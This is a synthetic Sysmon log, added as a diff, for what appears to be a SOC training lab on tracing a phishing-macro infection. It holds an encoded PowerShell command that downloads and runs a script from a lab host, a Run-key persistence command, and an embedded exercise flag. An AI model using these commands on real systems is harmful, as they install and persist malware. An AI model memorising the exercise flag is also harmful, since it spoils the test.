@@ -1,0 +1,183 @@
+<?xml version="1.0" encoding="utf-8"?>
+<!--
+  SYNTHETIC SAMPLE  -  SOC-200 Module 02  -  Microsoft-Windows-Sysmon/Operational
+  Shape matches `Get-WinEvent -LogName Microsoft-Windows-Sysmon/Operational | % { $_.ToXml() }`.
+  Host WS01. Scenario date 2026-12-15. Fake lab data only.
+
+  ProcessGuid crib (the join key across every Sysmon event a process causes):
+    CHROME     {b7e3f2a1-7a11-6938-0900-000000000900}  PID 7560
+    WINWORD    {b7e3f2a1-8c40-6938-0a00-000000000900}  PID 4120
+    POWERSHELL {b7e3f2a1-9f06-6938-0b00-000000000900}  PID 6700   <= follow this one
+-->
+<Events>
+
+  <!-- [S1] 09:02:10  ID 1  BENIGN  explorer.exe -> chrome.exe -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>1</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T09:02:10.901000000Z"/>
+      <EventRecordID>51010</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">-</Data>
+      <Data Name="UtcTime">2026-12-15 09:02:10.901</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-7a11-6938-0900-000000000900}</Data>
+      <Data Name="ProcessId">7560</Data>
+      <Data Name="Image">C:\Program Files\Google\Chrome\Application\chrome.exe</Data>
+      <Data Name="OriginalFileName">chrome.exe</Data>
+      <Data Name="CommandLine">"C:\Program Files\Google\Chrome\Application\chrome.exe"</Data>
+      <Data Name="User">CORP\jsmith</Data>
+      <Data Name="IntegrityLevel">Medium</Data>
+      <Data Name="Hashes">SHA256=5F2B7E9C1A44D0E3C8B6A1F09D2E4C7B3A5F8E1D0C9B2A4E6F7A8B9C0D1E2F3A4</Data>
+      <Data Name="ParentProcessId">5008</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="ParentCommandLine">C:\Windows\Explorer.EXE</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S2] 10:03:11  ID 1  explorer.exe -> WINWORD.EXE opening the phishing doc -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>1</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:11.330000000Z"/>
+      <EventRecordID>51188</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">-</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:11.330</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-8c40-6938-0a00-000000000900}</Data>
+      <Data Name="ProcessId">4120</Data>
+      <Data Name="Image">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+      <Data Name="OriginalFileName">WinWord.exe</Data>
+      <Data Name="CommandLine">"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\jsmith\Downloads\Invoice_4471.docm"</Data>
+      <Data Name="User">CORP\jsmith</Data>
+      <Data Name="IntegrityLevel">Medium</Data>
+      <Data Name="Hashes">SHA256=9A1C4E7B2D6F0A3C5E8B1D4F7A0C2E5B8D1F4A7C0E3B6D9F2A5C8E1B4D7F0A3C</Data>
+      <Data Name="ParentProcessId">5008</Data>
+      <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+      <Data Name="ParentCommandLine">C:\Windows\Explorer.EXE</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S3] 10:03:42  ID 1  *** WINWORD.EXE -> powershell.exe -enc  (the anomaly) *** -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>1</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:42.210000000Z"/>
+      <EventRecordID>51201</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">-</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:42.210</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-9f06-6938-0b00-000000000900}</Data>
+      <Data Name="ProcessId">6700</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="OriginalFileName">PowerShell.EXE</Data>
+      <Data Name="CommandLine">powershell.exe -nop -w hidden -enc JAB3ACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAgACQAdwAuAEQAbwB3AG4AbABvAGEAZABGAGkAbABlACgAJwBoAHQAdABwADoALwAvAHUAcABkAGEAdABlAHMALgBsAGEAYgAuAGwAbwBjAGEAbAA6ADgAMAA4ADAALwB1AC4AcABzADEAJwAsACAAIgAkAGUAbgB2ADoAQQBQAFAARABBAFQAQQBcAHUAcABkAGEAdABlAC4AcABzADEAIgApADsAIABJAEUAWAAgACgARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAIgAkAGUAbgB2ADoAQQBQAFAARABBAFQAQQBcAHUAcABkAGEAdABlAC4AcABzADEAIgAgAC0AUgBhAHcAKQAgACMAIABmAGwAYQBnACAAUwBPAEMAMgAwADAAewBzAGIAXwBsADAAZwBfAHIAZQB2AGUAYQBsAHMAXwB0AGgAZQBfAGQAbwB3AG4AbABvAGEAZABlAHIAfQA=</Data>
+      <Data Name="User">CORP\jsmith</Data>
+      <Data Name="IntegrityLevel">Medium</Data>
+      <Data Name="Hashes">SHA256=DE9F1A2B3C4D5E6F7A8B9C0D1E2F3A4B5C6D7E8F9A0B1C2D3E4F5A6B7C8D9E0F,MD5=7353F60B1739074EB17C5F4DDDEFE239</Data>
+      <Data Name="ParentProcessId">4120</Data>
+      <Data Name="ParentImage">C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE</Data>
+      <Data Name="ParentCommandLine">"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\jsmith\Downloads\Invoice_4471.docm"</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S4] 10:03:43  ID 22  DNS query by powershell -> updates.lab.local -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>22</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:43.015000000Z"/>
+      <EventRecordID>51203</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">dns-highrisk</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:43.015</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-9f06-6938-0b00-000000000900}</Data>
+      <Data Name="ProcessId">6700</Data>
+      <Data Name="QueryName">updates.lab.local</Data>
+      <Data Name="QueryStatus">0</Data>
+      <Data Name="QueryResults">::ffff:10.10.10.50;</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="User">CORP\jsmith</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S5] 10:03:44  ID 3  network connection by powershell -> 10.10.10.50:8080 -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>3</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:44.660000000Z"/>
+      <EventRecordID>51205</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">net-highrisk</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:44.660</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-9f06-6938-0b00-000000000900}</Data>
+      <Data Name="ProcessId">6700</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="User">CORP\jsmith</Data>
+      <Data Name="Protocol">tcp</Data>
+      <Data Name="Initiated">true</Data>
+      <Data Name="SourceIp">172.16.20.31</Data>
+      <Data Name="SourcePort">52014</Data>
+      <Data Name="DestinationIp">10.10.10.50</Data>
+      <Data Name="DestinationHostname">updates.lab.local</Data>
+      <Data Name="DestinationPort">8080</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S6] 10:03:45  ID 11  file create by powershell -> %APPDATA%\update.ps1 (dropped payload) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>11</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:45.120000000Z"/>
+      <EventRecordID>51208</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">file-drops</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:45.120</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-9f06-6938-0b00-000000000900}</Data>
+      <Data Name="ProcessId">6700</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="TargetFilename">C:\Users\jsmith\AppData\Roaming\update.ps1</Data>
+      <Data Name="CreationUtcTime">2026-12-15 10:03:45.118</Data>
+      <Data Name="User">CORP\jsmith</Data>
+    </EventData>
+  </Event>
+
+  <!-- [S7] 10:03:46  ID 13  registry value set -> Run key persistence (Updater) -->
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385f-c22a-43e0-bf4c-06f5698ffbd9}"/>
+      <EventID>13</EventID><Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+      <Computer>WS01.corp.local</Computer>
+      <TimeCreated SystemTime="2026-12-15T10:03:46.044000000Z"/>
+      <EventRecordID>51209</EventRecordID>
+    </System>
+    <EventData>
+      <Data Name="RuleName">reg-persist</Data>
+      <Data Name="EventType">SetValue</Data>
+      <Data Name="UtcTime">2026-12-15 10:03:46.044</Data>
+      <Data Name="ProcessGuid">{b7e3f2a1-9f06-6938-0b00-000000000900}</Data>
+      <Data Name="ProcessId">6700</Data>
+      <Data Name="Image">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="TargetObject">HKU\S-1-5-21-1532298917-3312911208-2234762894-1114\Software\Microsoft\Windows\CurrentVersion\Run\Updater</Data>
+      <Data Name="Details">powershell.exe -ep bypass -w hidden -f "C:\Users\jsmith\AppData\Roaming\update.ps1"</Data>
+      <Data Name="User">CORP\jsmith</Data>
+    </EventData>
+  </Event>
+
+</Events>
